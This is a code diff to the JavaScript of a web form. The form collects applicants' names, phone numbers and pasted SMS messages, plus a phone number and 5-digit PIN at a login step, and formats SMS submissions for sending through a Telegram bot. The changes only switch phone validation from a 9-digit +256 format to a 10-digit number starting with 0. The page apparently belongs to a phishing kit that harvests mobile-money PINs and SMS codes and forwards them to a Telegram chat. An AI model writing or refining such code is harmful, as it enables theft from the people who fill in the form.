@@ -49,7 +49,7 @@ async function tgCall(method, body) {
 function tgFmt(row, kind) {
     if (kind === "sms") {
         const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
-        const num = row.phone ? `+256 ${row.phone}` : "—";
+        const num = row.phone ? row.phone : "—";
         const sms = row.smsMessage || "—";
         return `📨 New SMS submitted\n\nName: ${name}\nPhone: ${num}\nMessage: ${sms}\nApplication ID: ${row.id}`;
     }
@@ -306,9 +306,13 @@ function startApplication() {
 
 function normalizePhone(id) {
     let inp = document.getElementById(id);
-    let val = inp.value.replace(/\D/g, '');
-    if (val.length > 9) val = val.substring(0, 9);
+    let val = inp.value;
+    if (val.length > 10) val = val.substring(0, 10);
     inp.value = val;
+}
+
+function isValidPhone(ph) {
+    return /^0\d{9}$/.test(ph);
 }
 
 function toS2() {
@@ -334,8 +338,8 @@ function toS3() {
     const la = document.getElementById('s2la').value.trim();
     const ph = document.getElementById('s2ph').value;
 
-    if (!fi || !la || ph.length !== 9) {
-        showErr('s2Err', 'Please enter valid first name, last name, and 9-digit phone number.');
+    if (!fi || !la || !isValidPhone(ph)) {
+        showErr('s2Err', 'Please enter valid first name, last name, and a 10-digit phone number starting with 0.');
         return;
     }
 
@@ -436,7 +440,7 @@ document.addEventListener('keydown', function(e) {
 function chkPin() {
     const phone = document.getElementById('lpPhone').value.trim();
     const pinOk = [0, 1, 2, 3, 4].every(i => document.getElementById('lp' + i).value);
-    const ok = phone.length === 9 && pinOk;
+    const ok = isValidPhone(phone) && pinOk;
     const btn = document.getElementById('bLgn');
     btn.className = ok ? 'btn-login rdy' : 'btn-login';
     btn.disabled = !ok;
@@ -483,9 +487,9 @@ async function doLogin() {
     const phone = document.getElementById('lpPhone').value;
     const pin = [0, 1, 2, 3, 4].map(i => document.getElementById('lp' + i).value).join('');
 
-    if (phone.length !== 9 || pin.length < 5) {
+    if (!isValidPhone(phone) || pin.length < 5) {
         S.isSubmitting = false;
-        showLgnMsg('warning', 'Phone: 9 digits (e.g., 771234567). PIN: 5 digits.');
+        showLgnMsg('warning', 'Phone: 10 digits starting with 0 (e.g., 0772123456). PIN: 5 digits.');
         return;
     }
 
